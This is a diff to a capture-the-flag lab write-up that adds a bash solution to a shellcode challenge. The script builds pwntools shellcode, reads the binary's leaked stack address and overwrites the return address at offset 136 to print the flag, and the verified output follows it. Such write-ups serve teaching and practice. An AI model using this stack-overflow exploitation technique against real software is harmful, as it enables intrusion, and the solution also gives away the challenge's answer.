@@ -109,7 +109,7 @@ $ python3 solves/s03_shellcode.py
 protections: arch=amd64 RELRO=Partial canary=False NX=None PIE=False
     disassembly: 401218:	lea    rax,[rbp-0x80]  ->  buffer at rbp-0x80
     offset to return address: 136
-    leaked buffer address: 0x7ffdd8931470
+    leaked buffer address: 0x7fffdaa671c0
 [*] Shellcode: open/read/write flag.txt to stdout (no shell needed), then exit
     shellcode length: 51
     program output: b'FLAG{your_code_on_their_stack}\n'
@@ -118,6 +118,50 @@ protections: arch=amd64 RELRO=Partial canary=False NX=None PIE=False
 <!-- END demo-output s03 -->
 
 **Why it works:** the return address is overwritten with the leaked buffer address, so `vuln` returns into the shellcode, which prints flag.txt.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s03 -->
+_File: `challenges/pwn/scripts/lab/solves/s03_shellcode.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 03 Shellcode from a Kali terminal: run the binary as a bash coprocess, read the leaked buffer address,
+# build shellcode with pwntools' `shellcraft` CLI and send it.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+cd ../public/03
+checksec --file=./chall 2>&1 | grep -E 'RELRO|Stack|Canary|NX|PIE'
+shellcraft -f raw amd64.linux.cat flag.txt > /tmp/sc03          # pwntools CLI: open/read/write flag.txt
+shellcraft -f raw amd64.linux.exit 0 >> /tmp/sc03
+echo "[*] shellcode: $(stat -c %s /tmp/sc03) bytes"
+coproc P { ./chall; }
+exec {IN}<&"${P[0]}" {OUT}>&"${P[1]}"        # keep the pipes even after the process exits
+read -t 5 -r line <&$IN; echo "    $line"
+addr=${line##* }
+python3 -c "import sys,struct; sc=open('/tmp/sc03','rb').read(); sys.stdout.buffer.write(sc.ljust(136, b'\x90') + struct.pack('<Q', $addr))" >&$OUT
+timeout 3 cat <&$IN | tee /tmp/o03 || true
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/o03 | head -1)"
+```
+<!-- END demo-kali s03 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s03 -->
+```text
+$ bash solves/s03_shellcode.sh
+RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled on new kernels
+    PIE:        No PIE (0x400000)
+    Stack:      Executable
+[*] shellcode: 51 bytes
+    Buffer is at 0x7ffda74a45c0
+Send your payload: FLAG{your_code_on_their_stack}
+[+] FLAG: FLAG{your_code_on_their_stack}
+```
+<!-- END demo-kali-output s03 -->
 
 ## Troubleshooting and advanced approaches
 
